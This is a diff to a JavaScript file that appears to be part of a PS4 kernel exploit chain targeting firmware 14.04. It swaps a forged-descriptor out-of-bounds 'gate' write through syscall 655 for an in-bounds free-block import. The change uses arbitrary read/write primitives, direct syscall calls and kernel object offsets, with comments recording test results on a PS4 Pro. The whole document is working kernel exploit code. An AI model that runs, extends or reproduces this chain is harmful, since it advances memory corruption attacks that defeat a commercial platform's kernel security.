@@ -1435,34 +1435,52 @@
         rows.push(row); continue; }
       CK("A-READY", "pair " + P.pair + " marker " + row.A.marker + " at Ava+0x400");
 
-      // ---- THE GATE: 655 descriptor write (no free DMEM block needed) ----
-      // Write ONE forged descriptor at the descriptor array (aliased at Ava)
-      // and call 655 on A's mapping: 826289E0 sets bit (GATE_DESC & 63) of
-      // A+0x8278+idx*8 = V+0x70+q*8, the same bit the old gate import set.
-      var _gIdx = ((GATE_DESC >>> 6) & 0xFFFF);
-      CK("GATE655", "pair " + P.pair + " desc " + h32(GATE_DESC) + " idx 0x"
-         + _gIdx.toString(16) + " bit " + (GATE_DESC & 63) + " -> A+0x"
-         + (0x8278 + _gIdx * 8).toString(16) + " = V+0x"
-         + (0x8278 + _gIdx * 8 - 0x14000).toString(16));
-      p.write4(am.va, GATE_DESC);
-      p.read4(am.va.add32(0x800));
-      row.gate_desc = h32(GATE_DESC);
-      row.gate_rb = h32(p.read4(am.va) >>> 0);
-      row.gate_oob = { mode: "655", rc: 0, errno: 0 };
-      if (row.gate_rb !== h32(GATE_DESC)) {
-        row.SKIP = "gate descriptor did not read back at Ava+0";
-        CK("PAIR-SKIP", "pair " + P.pair + " " + row.SKIP); rows.push(row); continue;
+      // ---- THE GATE: IN-BOUNDS IMPORT (no OOB write, no 655 syscall) -----
+      // History. The original gate imported a free block Jgate = idxA*64+b
+      // into A; the kernel then wrote that block's bitmap bit OOB at
+      // A+0x8278+idxA*8 = V+0x70+q*8 (V's bitmap-A leaf qword q). On a PS4
+      // Pro no such block is free for q=0x6B (the gate region there is only
+      // 0x60000..0x602BF). The 655-descriptor gate that replaced it (write a
+      // forged descriptor at Ava and call 655 on A) made the console show its
+      // system dialog "There is not enough free system memory." RIGHT AT that
+      // call: the persisted checkpoint log of build fw1404-1e07113eddac
+      // stops at AA14-GATE655 and nothing after it arrived. And the base
+      // console ran its whole chain with the gate bit never consumed by V's
+      // 654 (ORD0 blocks sit BELOW q there), so the gate bit is not needed
+      // for V's 654 to map V's own blocks.
+      // The gate is therefore a plain IN-BOUNDS import of ONE free block from
+      // a measured run into A: the kernel writes its bitmap bit inside A's
+      // own bitmap B (A+0x8278+(blk>>6)*8, inside A's 0x10480 object) and
+      // moves A's freeB by one -- the same counter change the old gate import
+      // made -- with no OOB write and no 655 call at all.
+      var gateBlk = -1;
+      for (var gb2 = 0; gb2 < RUNS.length && gateBlk < 0; gb2++) {
+        var gCand = [RUNS[gb2].lo, RUNS[gb2].lo + RUNS[gb2].n - 1];
+        for (var gc2 = 0; gc2 < gCand.length; gc2++) {
+          var gB = gCand[gc2];
+          if (gB < 0) continue;
+          if (gB >= Z && gB < Z + 12) continue;           // the prime window
+          if (gB >= ORD0 && gB < ORD0 + NEED) continue;    // V's ORD0 import
+          gateBlk = gB; break;
+        }
       }
-      row.gate_oob.rc = callAddr(WANT[655].addr, am.va, 0x10000, 0).i32|0;
-      row.gate_oob.errno = row.gate_oob.rc === 0 ? 0 : E();
+      row.gate_blk = gateBlk < 0 ? null : h32(gateBlk);
+      row.gate_addr = gateBlk < 0 ? null
+        : ("A+0x" + (0x8278 + (gateBlk >>> 6) * 8).toString(16));
+      CK("GATE-INBOUNDS", "pair " + P.pair + " import free block "
+         + (gateBlk < 0 ? "NONE" : h32(gateBlk)) + " into A -> bit at "
+         + row.gate_addr + " (in-bounds, no OOB, no 655)");
+      if (gateBlk < 0) { row.SKIP = "no free block for an in-bounds gate";
+        CK("PAIR-SKIP", "pair " + P.pair + " " + row.SKIP); rows.push(row); continue; }
+      row.gate_oob = imp(Afd, gateBlk, 1);
       row.A_cnt_after_gate = cnt(Afd);
       row.gate_after = h32(p.read4(am.va) >>> 0);
-      if (row.gate_oob.rc !== 0) { row.SKIP = "gate 655 failed";
-        CK("PAIR-SKIP", "pair " + P.pair + " gate 655 rc " + row.gate_oob.rc
+      if (row.gate_oob.rc !== 0) { row.SKIP = "gate import failed";
+        CK("PAIR-SKIP", "pair " + P.pair + " gate import rc " + row.gate_oob.rc
            + " errno " + row.gate_oob.errno);
         rows.push(row); continue; }
-      CK("GATE-DONE", "pair " + P.pair + " 655 gate issued, desc now " + row.gate_after
-         + ", A " + row.A_cnt_after_gate);
+      CK("GATE-DONE", "pair " + P.pair + " in-bounds gate import ok, A "
+         + row.A_cnt_after_gate);
 
       row.V = {};
       row.V.imp = imp(Vfd, P._b0, NORD); row.V.c1 = cnt(Vfd);
